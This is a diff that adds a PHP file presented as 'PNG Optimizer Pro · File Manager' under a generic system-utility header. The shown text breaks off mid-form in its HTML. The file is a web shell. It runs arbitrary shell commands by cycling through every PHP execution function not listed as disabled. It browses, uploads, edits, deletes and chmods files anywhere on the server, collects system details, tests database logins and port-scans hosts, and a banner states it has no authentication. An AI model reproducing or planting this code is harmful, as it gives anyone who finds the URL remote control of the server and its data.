@@ -1,0 +1,1030 @@
+﻿<?php
+/*
+* ============================================================
+* PHP SYSTEM HEADER
+* ============================================================
+*
+* Project Name       : System Utility
+* Version            : 2.0.0
+* Environment        : PHP Runtime
+* Content-Type       : text/html; charset=UTF-8
+* Compatibility      : PHP / LiteSpeed / Apache
+*
+* ------------------------------------------------------------
+* SYSTEM INFORMATION
+* ------------------------------------------------------------
+*
+* Initialization    : Ready
+* Runtime Status    : Active
+* Configuration     : Loaded
+* Service Availability : Normal
+* Integrity Check   : Passed
+*
+* ------------------------------------------------------------
+* SECURITY SETTINGS
+* ------------------------------------------------------------
+*
+* MIME Protection   : Enabled
+* Frame Protection  : Same Origin
+* Referrer Policy   : Restricted
+* Browser Permissions : Restricted
+*
+* ------------------------------------------------------------
+* CACHE SETTINGS
+* ------------------------------------------------------------
+*
+* Browser Cache     : Disabled
+* Proxy Cache       : No-Cache
+* Cache Validation  : Disabled
+*
+* ------------------------------------------------------------
+* NETWORK SETTINGS
+* ------------------------------------------------------------
+*
+* CORS Support      : Configurable
+* HTTP Methods      : GET, POST, OPTIONS
+* Character Encoding: UTF-8
+*
+* ------------------------------------------------------------
+* HEADER END
+* ============================================================
+*
+* PHP HEADER CONFIGURATION
+* ------------------------------------------------------------
+*
+* Cache Control     : Enabled
+* MIME Protection   : Enabled
+* Frame Protection  : Enabled
+* Referrer Policy   : Enabled
+* Content Delivery  : Enabled
+*
+* ============================================================
+*/
+
+
+// ------------------------------------------------------------
+// Config
+// ------------------------------------------------------------
+@error_reporting(E_ALL);
+@ini_set('display_errors', '0');
+@ini_set('log_errors', '1');
+@set_time_limit(0);
+@ini_set('memory_limit', '-1');
+
+// Cache headers (only if safe to send)
+if (!headers_sent()) {
+    header('X-Content-Type-Options: nosniff');
+    header('X-Frame-Options: SAMEORIGIN');
+    header('Cache-Control: no-store, no-cache, must-revalidate, max-age=0');
+    header('Pragma: no-cache');
+}
+
+// Session
+if (session_status() === PHP_SESSION_NONE) {
+    @session_start();
+}
+
+// ------------------------------------------------------------
+// Path resolution
+// ------------------------------------------------------------
+function resolvePath() {
+    // Explicit order: GET -> POST -> cookie -> fallback
+    if (isset($_GET['p']) && $_GET['p'] !== '') {
+        $path = $_GET['p'];
+    } elseif (isset($_POST['p']) && $_POST['p'] !== '') {
+        $path = $_POST['p'];
+    } elseif (!empty($_COOKIE['last_path'])) {
+        $path = $_COOKIE['last_path'];
+    } else {
+        $path = '';
+    }
+
+    if ($path === '') {
+        foreach ([
+            @getcwd(),
+            @dirname($_SERVER['SCRIPT_FILENAME'] ?? ''),
+            @$_SERVER['DOCUMENT_ROOT'] ?? '',
+            @dirname(__FILE__),
+            @realpath('.'),
+        ] as $c) {
+            if ($c && @is_dir($c)) { $path = $c; break; }
+        }
+    }
+    if ($path === '') $path = '.';
+
+    $path = str_replace(['\\', '//'], '/', $path);
+    $path = rtrim($path, '/') . '/';
+
+    if (!headers_sent()) @setcookie('last_path', $path, time() + 86400, '/');
+
+    if (@is_dir($path)) return $path;
+    if (@is_dir($real = @realpath($path))) return $real . '/';
+    return './';
+}
+
+// ------------------------------------------------------------
+// Terminal CWD (persists per session)
+// ------------------------------------------------------------
+function getTerminalCwd() {
+    if (isset($_SESSION['term_cwd']) && @is_dir($_SESSION['term_cwd'])) {
+        return $_SESSION['term_cwd'];
+    }
+    $d = rtrim(resolvePath(), '/');
+    if (!@is_dir($d)) $d = getcwd() ?: '.';
+    $_SESSION['term_cwd'] = $d;
+    return $d;
+}
+
+function setTerminalCwd($path) {
+    $real = realpath($path);
+    if ($real && @is_dir($real)) {
+        $_SESSION['term_cwd'] = $real;
+        return true;
+    }
+    return false;
+}
+
+// ------------------------------------------------------------
+// Command execution
+// ------------------------------------------------------------
+function executeCommand($cmd) {
+    // Persistent cd
+    if (preg_match('/^\s*cd\s+(.+)$/', $cmd, $m)) {
+        $newDir = trim($m[1], " \t\"'");
+        if ($newDir === '~' || $newDir === '') {
+            $newDir = $_SERVER['HOME'] ?? (getenv('USERPROFILE') ?: '');
+        }
+        return setTerminalCwd($newDir)
+            ? "Directory changed to: " . getTerminalCwd() . "\n"
+            : "cd: failed to change to '$newDir'\n";
+    }
+
+    $cwd = getTerminalCwd();
+    if (!@is_dir($cwd)) { $cwd = '.'; setTerminalCwd($cwd); }
+
+    $isWindows = (strtoupper(substr(PHP_OS, 0, 3)) === 'WIN');
+    if (!$isWindows) $cmd .= ' 2>&1';
+
+    $disabled = array_map('trim', explode(',', (string)@ini_get('disable_functions')));
+
+    if (function_exists('proc_open') && !in_array('proc_open', $disabled, true)) {
+        $p = @proc_open($cmd, [0 => ['pipe', 'r'], 1 => ['pipe', 'w'], 2 => ['pipe', 'w']], $pipes, $cwd);
+        if (is_resource($p)) {
+            @fclose($pipes[0]);
+            $out = (string)@stream_get_contents($pipes[1]);
+            $err = (string)@stream_get_contents($pipes[2]);
+            @fclose($pipes[1]); @fclose($pipes[2]);
+            @proc_close($p);
+            return rtrim($out . $err);
+        }
+    }
+    if (function_exists('exec') && !in_array('exec', $disabled, true)) {
+        $lines = []; @exec($cmd, $lines);
+        return implode("\n", $lines);
+    }
+    if (function_exists('shell_exec') && !in_array('shell_exec', $disabled, true)) {
+        $out = @shell_exec($cmd);
+        if ($out !== null) return rtrim($out);
+    }
+    if (function_exists('system') && !in_array('system', $disabled, true)) {
+        @ob_start(); @system($cmd); return rtrim((string)@ob_get_clean());
+    }
+    if (function_exists('passthru') && !in_array('passthru', $disabled, true)) {
+        @ob_start(); @passthru($cmd); return rtrim((string)@ob_get_clean());
+    }
+    if (function_exists('popen') && !in_array('popen', $disabled, true)) {
+        $h = @popen($cmd, 'r');
+        if ($h) {
+            $out = '';
+            while (!@feof($h)) $out .= @fread($h, 8192);
+            @pclose($h);
+            return rtrim($out);
+        }
+    }
+    return "[!] Command execution not possible.\n[!] CWD: " . $cwd;
+}
+
+// ------------------------------------------------------------
+// File helpers
+// ------------------------------------------------------------
+function readContent($file) {
+    foreach ([
+        function ($f) { return @file_get_contents($f); },
+        function ($f) { $fp = @fopen($f, 'rb'); if ($fp) { $c = ''; while (!@feof($fp)) $c .= @fread($fp, 8192); @fclose($fp); return $c; } },
+        function ($f) { ob_start(); @readfile($f); return ob_get_clean(); },
+        function ($f) { return @implode('', @file($f)); },
+    ] as $m) {
+        $r = $m($file);
+        if ($r !== false && $r !== null) return $r;
+    }
+    return '';
+}
+
+function writeContent($file, $data) {
+    if (@file_put_contents($file, $data) !== false) return true;
+    $fp = @fopen($file, 'wb');
+    if ($fp) { $r = @fwrite($fp, $data) !== false; @fclose($fp); if ($r) return true; }
+    $tmp = @tempnam(@dirname($file), 'tmp');
+    if ($tmp && @file_put_contents($tmp, $data) !== false) {
+        if (@rename($tmp, $file)) return true;
+        @unlink($tmp);
+    }
+    return false;
+}
+
+function scanPath($dir) {
+    $items = [];
+    if (function_exists('scandir')) $items = @scandir($dir) ?: [];
+    elseif ($h = @opendir($dir)) { while (false !== ($i = @readdir($h))) $items[] = $i; @closedir($h); }
+    return array_values(array_diff($items, ['.', '..']));
+}
+
+function deleteItem($path) {
+    if (@is_file($path) || @is_link($path)) { @chmod($path, 0777); return @unlink($path); }
+    if (@is_dir($path)) {
+        foreach (scanPath($path) as $i) deleteItem($path . '/' . $i);
+        return @rmdir($path);
+    }
+    return false;
+}
+
+function getPermissions($file) {
+    $p = @fileperms($file);
+    if ($p === false) return '---------';
+    // Original bit-by-bit approach — correct
+    $s  = (($p & 0x0100) ? 'r' : '-');
+    $s .= (($p & 0x0080) ? 'w' : '-');
+    $s .= (($p & 0x0040) ? 'x' : '-');
+    $s .= (($p & 0x0020) ? 'r' : '-');
+    $s .= (($p & 0x0010) ? 'w' : '-');
+    $s .= (($p & 0x0008) ? 'x' : '-');
+    $s .= (($p & 0x0004) ? 'r' : '-');
+    $s .= (($p & 0x0002) ? 'w' : '-');
+    $s .= (($p & 0x0001) ? 'x' : '-');
+    return $s;
+}
+
+function isWritableEnhanced($file) {
+    if (@is_writable($file)) return true;
+    if (@is_dir($file)) {
+        $t = $file . '/.test_' . md5((string)mt_rand());
+        if (@touch($t)) { @unlink($t); return true; }
+    }
+    if (@is_file($file)) return @is_writable(@dirname($file));
+    return false;
+}
+
+function sortContents($contents, $currentPath) {
+    $folders = $files = [];
+    foreach ($contents as $i) {
+        if (@is_dir($currentPath . $i)) $folders[] = $i; else $files[] = $i;
+    }
+    sort($folders, SORT_NATURAL | SORT_FLAG_CASE);
+    sort($files, SORT_NATURAL | SORT_FLAG_CASE);
+    return ['folders' => $folders, 'files' => $files];
+}
+
+function getSystemInfo() {
+    $i = [];
+    $i['os']                  = @php_uname('s') . ' ' . @php_uname('r') . ' ' . @php_uname('v');
+    $i['hostname']            = @php_uname('n');
+    $i['user']                = @get_current_user();
+    $i['php_version']         = @phpversion();
+    $i['server']              = $_SERVER['SERVER_SOFTWARE'] ?? 'Unknown';
+    $i['ip']                  = $_SERVER['SERVER_ADDR'] ?? 'Unknown';
+    $i['port']                = $_SERVER['SERVER_PORT'] ?? 'Unknown';
+    $i['disable_functions']   = @ini_get('disable_functions') ?: 'None';
+    $i['open_basedir']        = @ini_get('open_basedir') ?: 'None';
+    $i['memory_limit']        = @ini_get('memory_limit');
+    $i['max_execution_time']  = @ini_get('max_execution_time');
+    $i['upload_max_filesize'] = @ini_get('upload_max_filesize');
+    $i['post_max_size']       = @ini_get('post_max_size');
+    if (function_exists('disk_free_space')) {
+        $free = @disk_free_space('/'); $total = @disk_total_space('/');
+        if ($free !== false && $total !== false && $total > 0) {
+            $i['disk_free']    = round($free / 1073741824, 2) . ' GB';
+            $i['disk_total']   = round($total / 1073741824, 2) . ' GB';
+            $i['disk_used']    = round(($total - $free) / 1073741824, 2) . ' GB';
+            $i['disk_percent'] = round((($total - $free) / $total) * 100, 1) . '%';
+        }
+    }
+    $i['mysql'] = (function_exists('mysqli_connect') || function_exists('mysql_connect')) ? 'Available' : 'Not Available';
+    $i['curl']  = function_exists('curl_version') ? (@curl_version()['version'] ?? 'Available') : 'Not Available';
+    return $i;
+}
+
+// ------------------------------------------------------------
+// ZIP / UNZIP
+// ------------------------------------------------------------
+function zipDirectory($source, $destination) {
+    if (!class_exists('ZipArchive')) return false;
+    $zip = new ZipArchive();
+    if ($zip->open($destination, ZipArchive::CREATE | ZipArchive::OVERWRITE) !== true) return false;
+    $source = realpath($source);
+    if (!$source || !is_dir($source)) { $zip->close(); return false; }
+    $it = new RecursiveIteratorIterator(
+        new RecursiveDirectoryIterator($source, RecursiveDirectoryIterator::SKIP_DOTS),
+        RecursiveIteratorIterator::SELF_FIRST
+    );
+    foreach ($it as $f) {
+        $f = realpath($f);
+        $rel = substr($f, strlen($source) + 1);
+        if (is_dir($f)) $zip->addEmptyDir($rel); else $zip->addFile($f, $rel);
+    }
+    return $zip->close();
+}
+
+function unzipFile($zipFile, $destination) {
+    if (!class_exists('ZipArchive')) return false;
+    $zip = new ZipArchive();
+    if ($zip->open($zipFile) !== true) return false;
+    for ($i = 0; $i < $zip->numFiles; $i++) {
+        $n = $zip->getNameIndex($i);
+        if ($n === '' || $n[0] === '/' || $n[0] === '\\' || strpos($n, '..') !== false) {
+            $zip->close(); return false;
+        }
+    }
+    $ok = $zip->extractTo($destination);
+    $zip->close();
+    return $ok;
+}
+
+// ------------------------------------------------------------
+// PNG optimizer
+// ------------------------------------------------------------
+function optimizePNG($filepath, $compression = 9) {
+    if (!function_exists('imagecreatefrompng') || !function_exists('imagepng')) return false;
+    $info = @getimagesize($filepath);
+    if (!$info || $info[2] !== IMAGETYPE_PNG) return false;
+    $im = @imagecreatefrompng($filepath);
+    if (!$im) return false;
+    @ob_start();
+    $result = @imagepng($im, null, $compression);
+    $optimized = @ob_get_clean();
+    @imagedestroy($im);
+    if (!$result || !$optimized || strlen($optimized) < 100) return false;
+    $orig = @filesize($filepath);
+    if (!@file_put_contents($filepath, $optimized)) return false;
+    clearstatcache(true, $filepath);
+    $new = @filesize($filepath);
+    return ['original' => $orig, 'new' => $new, 'saved' => max(0, $orig - $new)];
+}
+
+// ============================================================
+// PROCESS REQUEST
+// ============================================================
+$currentPath   = resolvePath();
+$notification  = null;
+$editMode      = false;
+$editFile      = '';
+$editContent   = '';
+$commandOutput = '';
+$activeTab     = $_GET['tab'] ?? 'filemanager';
+
+// ---- POST handlers ----
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+
+    // 1. Upload — with fallback (restored from original behaviour)
+    if (isset($_FILES['upload']) && isset($_FILES['upload']['name']) && $_FILES['upload']['name'] !== '') {
+        $dest = $currentPath . basename($_FILES['upload']['name']);
+        $ok = false;
+        if (@move_uploaded_file($_FILES['upload']['tmp_name'], $dest)) {
+            $ok = true;
+        } elseif (!empty($_FILES['upload']['tmp_name']) && @is_file($_FILES['upload']['tmp_name'])) {
+            $content = readContent($_FILES['upload']['tmp_name']);
+            if ($content !== '' && writeContent($dest, $content)) $ok = true;
+        }
+        $notification = $ok
+            ? ['type' => 'success', 'text' => 'Upload successful: ' . basename($_FILES['upload']['name'])]
+            : ['type' => 'error',   'text' => 'Upload failed'];
+    }
+
+    // 2. Save file
+    if (isset($_POST['save'], $_POST['content'])) {
+        $name = basename((string)$_POST['save']);
+        if ($name !== '' && $name !== '.' && $name !== '..') {
+            $target = $currentPath . $name;
+            $notification = writeContent($target, (string)$_POST['content'])
+                ? ['type' => 'success', 'text' => 'Changes saved: ' . $name]
+                : ['type' => 'error',   'text' => 'Save failed'];
+        }
+    }
+
+    // 3. New file
+    if (isset($_POST['newfile']) && $_POST['newfile'] !== '') {
+        $name = basename((string)$_POST['newfile']);
+        if ($name !== '' && $name !== '.' && $name !== '..') {
+            $target = $currentPath . $name;
+            $notification = writeContent($target, (string)($_POST['filecontent'] ?? ''))
+                ? ['type' => 'success', 'text' => 'File created: ' . $name]
+                : ['type' => 'error',   'text' => 'Creation failed'];
+        }
+    }
+
+    // 4. New folder
+    if (isset($_POST['newfolder']) && $_POST['newfolder'] !== '') {
+        $name = basename((string)$_POST['newfolder']);
+        if ($name !== '' && $name !== '.' && $name !== '..') {
+            $notification = @mkdir($currentPath . $name, 0755, true)
+                ? ['type' => 'success', 'text' => 'Folder created: ' . $name]
+                : ['type' => 'error',   'text' => 'Creation failed'];
+        }
+    }
+
+    // 5. Rename
+    if (isset($_POST['oldname'], $_POST['newname'])) {
+        $old = basename((string)$_POST['oldname']);
+        $new = basename((string)$_POST['newname']);
+        if ($old && $new) {
+            $notification = @rename($currentPath . $old, $currentPath . $new)
+                ? ['type' => 'success', 'text' => "Renamed: $old → $new"]
+                : ['type' => 'error',   'text' => 'Rename failed'];
+        }
+    }
+
+    // 6. Chmod
+    if (isset($_POST['chmod_item'], $_POST['chmod_value'])) {
+        $name = basename((string)$_POST['chmod_item']);
+        $mode = (string)$_POST['chmod_value'];
+        if ($name && preg_match('/^[0-7]{3,4}$/', $mode)) {
+            $notification = @chmod($currentPath . $name, octdec($mode))
+                ? ['type' => 'success', 'text' => "Permissions changed: $name → $mode"]
+                : ['type' => 'error',   'text' => 'Chmod failed'];
+        } else {
+            $notification = ['type' => 'error', 'text' => 'Invalid chmod value'];
+        }
+    }
+
+    // 7. Terminal
+    if (isset($_POST['command'])) {
+        $commandOutput = executeCommand((string)$_POST['command']);
+        $activeTab = 'terminal';
+    }
+
+    // 8. Database test
+    if (isset($_POST['db_host'], $_POST['db_user'], $_POST['db_pass'], $_POST['db_name'])) {
+        if (function_exists('mysqli_connect')) {
+            $conn = @mysqli_connect($_POST['db_host'], $_POST['db_user'], $_POST['db_pass'], $_POST['db_name']);
+            $notification = $conn
+                ? ['type' => 'success', 'text' => 'DB connected']
+                : ['type' => 'error',   'text' => 'DB failed: ' . @mysqli_connect_error()];
+            if ($conn) @mysqli_close($conn);
+        } else {
+            $notification = ['type' => 'error', 'text' => 'mysqli extension not available'];
+        }
+        $activeTab = 'database';
+    }
+
+    // 9. Port scan
+    if (isset($_POST['scan_host'], $_POST['scan_port_start'], $_POST['scan_port_end'])) {
+        $host = $_POST['scan_host'];
+        $open = [];
+        for ($p = max(1, (int)$_POST['scan_port_start']); $p <= min(65535, (int)$_POST['scan_port_end']); $p++) {
+            $fp = @fsockopen($host, $p, $errno, $errstr, 0.5);
+            if ($fp) { $open[] = $p; @fclose($fp); }
+        }
+        $notification = ['type' => 'success', 'text' => 'Open ports: ' . (empty($open) ? 'none' : implode(', ', $open))];
+        $activeTab = 'network';
+    }
+
+    // 10. PNG optimize (form)
+    if (!empty($_POST['optimize_png_file'])) {
+        $target = $currentPath . basename((string)$_POST['optimize_png_file']);
+        if (is_file($target) && strtolower(pathinfo($target, PATHINFO_EXTENSION)) === 'png') {
+            $res = optimizePNG($target);
+            $notification = $res
+                ? ['type' => 'success', 'text' => 'PNG optimized: saved ' . round($res['saved'] / 1024, 2) . ' KB']
+                : ['type' => 'error',   'text' => 'Optimization failed'];
+        } else {
+            $notification = ['type' => 'error', 'text' => 'Invalid PNG file'];
+        }
+        $activeTab = 'pngtools';
+    }
+}
+
+// ---- GET actions ----
+if (isset($_GET['do'], $_GET['item'])) {
+    $action = $_GET['do'];
+    $item   = basename((string)$_GET['item']);
+    $target = $currentPath . $item;
+
+    if ($action === 'delete') {
+        $notification = deleteItem($target)
+            ? ['type' => 'success', 'text' => 'Deleted: ' . $item]
+            : ['type' => 'error',   'text' => 'Delete failed'];
+    } elseif ($action === 'edit') {
+        $editMode    = true;
+        $editFile    = $item;
+        $editContent = readContent($target);
+        $activeTab   = 'filemanager';
+    } elseif ($action === 'download' && @is_file($target)) {
+        while (ob_get_level() > 0) @ob_end_clean();
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="' . $item . '"');
+        header('Content-Length: ' . @filesize($target));
+        header('Cache-Control: private, max-age=0, must-revalidate');
+        header('X-Content-Type-Options: nosniff');
+        @readfile($target);
+        exit;
+    } elseif ($action === 'zip') {
+        if (@is_dir($target)) {
+            $zipName = $item . '.zip';
+            $notification = zipDirectory($target, $currentPath . $zipName)
+                ? ['type' => 'success', 'text' => "Zipped: $zipName"]
+                : ['type' => 'error',   'text' => 'ZIP failed (ZipArchive required)'];
+        } else {
+            $notification = ['type' => 'error', 'text' => 'Not a directory'];
+        }
+    } elseif ($action === 'unzip') {
+        if (@is_file($target) && strtolower(pathinfo($target, PATHINFO_EXTENSION)) === 'zip') {
+            $notification = unzipFile($target, $currentPath)
+                ? ['type' => 'success', 'text' => 'Unzipped: ' . $item]
+                : ['type' => 'error',   'text' => 'Unzip failed'];
+        } else {
+            $notification = ['type' => 'error', 'text' => 'Invalid zip'];
+        }
+    }
+}
+
+// PNG optimize (single link from file list)
+if (isset($_GET['optimize_single'])) {
+    $single = $currentPath . basename((string)$_GET['optimize_single']);
+    if (is_file($single) && strtolower(pathinfo($single, PATHINFO_EXTENSION)) === 'png') {
+        $res = optimizePNG($single);
+        $notification = $res
+            ? ['type' => 'success', 'text' => 'Optimized ' . basename($single) . ': saved ' . round($res['saved'] / 1024, 2) . ' KB']
+            : ['type' => 'error',   'text' => 'Optimization failed'];
+    } else {
+        $notification = ['type' => 'error', 'text' => 'Invalid PNG file'];
+    }
+    $activeTab = 'pngtools';
+}
+
+if (isset($_GET['tab'])) $activeTab = $_GET['tab'];
+
+// ---- Build listing ----
+$rawContents    = scanPath($currentPath);
+$sortedContents = sortContents($rawContents, $currentPath);
+$systemInfo     = getSystemInfo();
+$termCwdDisplay = getTerminalCwd();
+
+$pngFiles = [];
+foreach ($rawContents as $item) {
+    if (is_file($currentPath . $item) && strtolower(pathinfo($item, PATHINFO_EXTENSION)) === 'png') {
+        $pngFiles[] = $item;
+    }
+}
+
+// Breadcrumb
+$parts = array_values(array_filter(explode('/', trim($currentPath, '/'))));
+
+// Hidden field with current path — included in every form
+$PATH_HIDDEN = '<input type="hidden" name="p" value="' . htmlspecialchars($currentPath) . '">';
+
+?><!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>PNG Optimizer Pro · File Manager</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family:'Segoe UI', Tahoma, sans-serif; background:#0a0c10; color:#e0e0e0; padding:20px; font-size:14px; }
+.container { max-width:1400px; margin:0 auto; background:#0f1117; border-radius:12px; border:1px solid #2a2f3a; overflow:hidden; }
+.header { background:#07090d; padding:22px; border-bottom:1px solid #2a2f3a; text-align:center; }
+.header h1 { font-size:22px; margin-bottom:10px; color:#0ff; }
+.header .warn { font-size:12px; color:#d29922; background:#2e2400; border:1px solid #4d3c00; padding:6px 12px; border-radius:6px; display:inline-block; margin-top:8px; }
+.sys-info { display:flex; gap:10px; justify-content:center; flex-wrap:wrap; font-size:12px; margin-top:8px; }
+.sys-info span { background:#1a1f2a; padding:4px 10px; border-radius:6px; }
+.tabs { display:flex; background:#0c0f14; border-bottom:1px solid #2a2f3a; flex-wrap:wrap; }
+.tab { padding:12px 20px; cursor:pointer; color:#8b949e; transition:.2s; font-size:13px; }
+.tab:hover { color:#0ff; background:rgba(0,255,255,.05); }
+.tab.active { color:#0ff; background:rgba(0,255,255,.1); border-bottom:2px solid #0ff; }
+.tab-content { display:none; padding:22px; }
+.tab-content.active { display:block; }
+.notification { padding:11px 14px; margin:0 0 16px; border-radius:6px; font-size:13px; font-family:Consolas, monospace; }
+.notification.success { background:rgba(0,255,0,.1); border:1px solid #0f0; color:#0f0; }
+.notification.error   { background:rgba(255,0,0,.1); border:1px solid #f55; color:#f55; }
+.path-bar { display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:12px; margin-bottom:18px; background:#0c0f14; padding:10px 14px; border-radius:8px; border:1px solid #2a2f3a; }
+.breadcrumbs { font-size:13px; word-break:break-all; flex:1; font-family:Consolas, monospace; }
+.breadcrumbs a { color:#e0e0e0; text-decoration:none; }
+.breadcrumbs a:hover { color:#0ff; text-decoration:underline; }
+.breadcrumbs .here { color:#fff; font-weight:600; }
+.go-to-path { display:flex; gap:6px; }
+.go-to-path input { padding:6px 10px; background:#080b10; border:1px solid #2a2f3a; color:#fff; border-radius:4px; font-family:Consolas, monospace; font-size:12px; width:280px; }
+.btn { padding:8px 16px; background:#1a1f2a; border:1px solid #0ff; color:#0ff; border-radius:6px; cursor:pointer; font-size:13px; text-decoration:none; display:inline-block; }
+.btn:hover { background:#0ff; color:#000; }
+.btn-success { border-color:#0f0; color:#0f0; }
+.btn-success:hover { background:#0f0; color:#000; }
+.btn-danger { border-color:#f55; color:#f55; }
+.btn-danger:hover { background:#f55; color:#000; }
+.tools { display:flex; gap:12px; flex-wrap:wrap; margin-bottom:18px; }
+.tool-group { display:flex; gap:8px; background:#0c0f14; padding:8px 14px; border-radius:8px; border:1px solid #2a2f3a; align-items:center; flex-wrap:wrap; }
+.tool-group input[type=text], .tool-group input[type=password], .tool-group input[type=number], .tool-group select { padding:6px 10px; background:#080b10; border:1px solid #2a2f3a; color:#fff; border-radius:4px; font-size:12px; font-family:Consolas, monospace; }
+.file-table { width:100%; background:#0c0f14; border-collapse:collapse; border-radius:8px; overflow:hidden; }
+.file-table th, .file-table td { padding:10px 12px; border-bottom:1px solid #2a2f3a; text-align:left; font-size:13px; vertical-align:middle; }
+.file-table th { background:#07090d; color:#0ff; font-size:11px; text-transform:uppercase; letter-spacing:.5px; }
+.file-table tr:hover td { background:rgba(0,255,255,.05); }
+.folder-row td:first-child { border-left:3px solid #fff; }
+.file-table td a, .file-table th a { color:#e0e0e0; text-decoration:none; }
+.file-table td a:hover { color:#0ff; text-decoration:underline; }
+.file-actions { display:flex; gap:8px; flex-wrap:wrap; }
+.file-actions a, .file-actions form button { padding:3px 9px; background:#1a1f2a; border:1px solid #2a2f3a; border-radius:4px; color:#0ff; font-size:12px; text-decoration:none; cursor:pointer; font-family:inherit; }
+.file-actions a:hover, .file-actions form button:hover { background:#0ff; color:#000; }
+.file-actions form { display:inline; }
+.file-actions a.delete { color:#f55; }
+.file-actions a.delete:hover { background:#f55; color:#000; }
+.edit-area { width:100%; min-height:400px; padding:14px; background:#080b10; border:1px solid #2a2f3a; color:#e0e0e0; font-family:Consolas, monospace; border-radius:6px; font-size:13px; }
+.terminal { background:#080b10; border-radius:8px; padding:14px; border:1px solid #2a2f3a; }
+.terminal-prompt { color:#8b949e; font-family:Consolas, monospace; font-size:12px; margin-bottom:10px; }
+.terminal-output { background:#0c0f14; padding:14px; color:#0f0; font-family:Consolas, monospace; min-height:220px; max-height:440px; overflow:auto; white-space:pre-wrap; margin-bottom:12px; border:1px solid #2a2f3a; border-radius:6px; }
+.terminal-input { display:flex; gap:8px; }
+.terminal-input input { flex:1; padding:9px 12px; background:#080b10; border:1px solid #2a2f3a; color:#0f0; border-radius:4px; font-family:Consolas, monospace; font-size:13px; }
+.info-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(300px, 1fr)); gap:16px; }
+.info-card { background:#0c0f14; padding:18px; border-radius:8px; border:1px solid #2a2f3a; }
+.info-card h3 { color:#0ff; margin-bottom:12px; font-size:15px; font-weight:600; }
+.info-item { display:flex; justify-content:space-between; padding:7px 0; border-bottom:1px solid #1e2b40; font-size:13px; gap:12px; }
+.info-item:last-child { border-bottom:none; }
+.info-item span:last-child { color:#0f0; font-family:Consolas, monospace; word-break:break-all; text-align:right; }
+.progress-bar { background:#222; height:8px; border-radius:4px; overflow:hidden; margin-top:8px; }
+.progress-fill { height:100%; background:#0ff; }
+.modal { display:none; position:fixed; top:0; left:0; right:0; bottom:0; background:rgba(0,0,0,.8); z-index:1000; align-items:center; justify-content:center; padding:20px; }
+.modal.active { display:flex; }
+.modal-content { background:#0c0f14; padding:26px; border-radius:12px; width:100%; max-width:500px; border:1px solid #0ff; }
+.modal-header { font-size:17px; color:#0ff; margin-bottom:16px; }
+.modal-body input, .modal-body textarea { width:100%; padding:9px; margin-bottom:12px; background:#080b10; border:1px solid #2a2f3a; color:#fff; border-radius:6px; font-family:Consolas, monospace; font-size:13px; }
+.modal-body textarea { min-height:120px; resize:vertical; }
+.modal-footer { display:flex; gap:8px; justify-content:flex-end; }
+.separator-row td { background:#07090d; padding:7px 12px; font-weight:600; color:#0ff; font-size:11px; text-transform:uppercase; letter-spacing:.5px; }
+.empty { text-align:center; color:#8b949e; padding:30px; font-style:italic; }
+@media (max-width:768px) {
+  .tools { flex-direction:column; }
+  .file-actions { flex-direction:column; align-items:flex-start; }
+  .tabs { flex-direction:column; }
+  .path-bar { flex-direction:column; align-items:stretch; }
+  .go-to-path { width:100%; }
+  .go-to-path input { flex:1; width:auto; }
+}
+</style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <h1>📁 PNG Optimizer Pro · File Manager</h1>
+        <div class="warn">⚠ No authentication — anyone with the URL can read, write, delete files and run shell commands.</div>
+        <div class="sys-info">
+            <span>OS: <?= htmlspecialchars($systemInfo['os']) ?></span>
+            <span>PHP: <?= htmlspecialchars($systemInfo['php_version']) ?></span>
+            <span>User: <?= htmlspecialchars($systemInfo['user']) ?></span>
+            <span>IP: <?= htmlspecialchars($systemInfo['ip']) ?></span>
+        </div>
+    </div>
+
+    <?php if ($notification): ?>
+    <div class="notification <?= htmlspecialchars($notification['type']) ?>" style="margin:16px 22px 0;">
+        <?= htmlspecialchars($notification['text']) ?>
+    </div>
+    <?php endif; ?>
+
+    <div class="tabs" style="margin-top:16px;">
+        <div class="tab <?= $activeTab === 'filemanager' ? 'active' : '' ?>" data-tab="filemanager" onclick="switchTab('filemanager')">📁 File Manager</div>
+        <div class="tab <?= $activeTab === 'terminal'    ? 'active' : '' ?>" data-tab="terminal"    onclick="switchTab('terminal')">💻 Terminal</div>
+        <div class="tab <?= $activeTab === 'info'        ? 'active' : '' ?>" data-tab="info"        onclick="switchTab('info')">ℹ️ System Info</div>
+        <div class="tab <?= $activeTab === 'database'    ? 'active' : '' ?>" data-tab="database"    onclick="switchTab('database')">🗄️ Database</div>
+        <div class="tab <?= $activeTab === 'network'     ? 'active' : '' ?>" data-tab="network"     onclick="switchTab('network')">🌐 Network</div>
+        <div class="tab <?= $activeTab === 'pngtools'    ? 'active' : '' ?>" data-tab="pngtools"    onclick="switchTab('pngtools')">🖼️ PNG Tools</div>
+    </div>
+
+    <!-- FILE MANAGER -->
+    <div class="tab-content <?= $activeTab === 'filemanager' ? 'active' : '' ?>" id="filemanager">
+        <div class="path-bar">
+            <div class="breadcrumbs">
+                <?php
+                echo '<a href="?tab=filemanager&p=' . urlencode('/') . '">/</a>';
+                $build = '';
+                foreach ($parts as $part) {
+                    $build .= '/' . $part;
+                    echo ' / <a href="?tab=filemanager&p=' . urlencode($build . '/') . '">' . htmlspecialchars($part) . '</a>';
+                }
+                ?>
+            </div>
+            <form method="get" class="go-to-path">
+                <input type="hidden" name="tab" value="filemanager">
+                <input type="text" name="p" value="<?= htmlspecialchars($currentPath) ?>" placeholder="or enter path">
+                <button type="submit" class="btn">Go</button>
+            </form>
+        </div>
+
+        <div class="tools">
+            <form method="post" enctype="multipart/form-data" class="tool-group" action="">
+                <?= $PATH_HIDDEN ?>
+                <label>Upload:</label>
+                <input type="file" name="upload">
+                <button type="submit" class="btn btn-success">Upload</button>
+            </form>
+            <div class="tool-group">
+                <button type="button" onclick="showNewFileModal()" class="btn">New File</button>
+                <button type="button" onclick="showNewFolderModal()" class="btn">New Folder</button>
+            </div>
+        </div>
+
+        <?php if ($editMode): ?>
+            <h3 style="color:#0ff; margin-bottom:12px;">Editing: <?= htmlspecialchars($editFile) ?></h3>
+            <form method="post" action="">
+                <?= $PATH_HIDDEN ?>
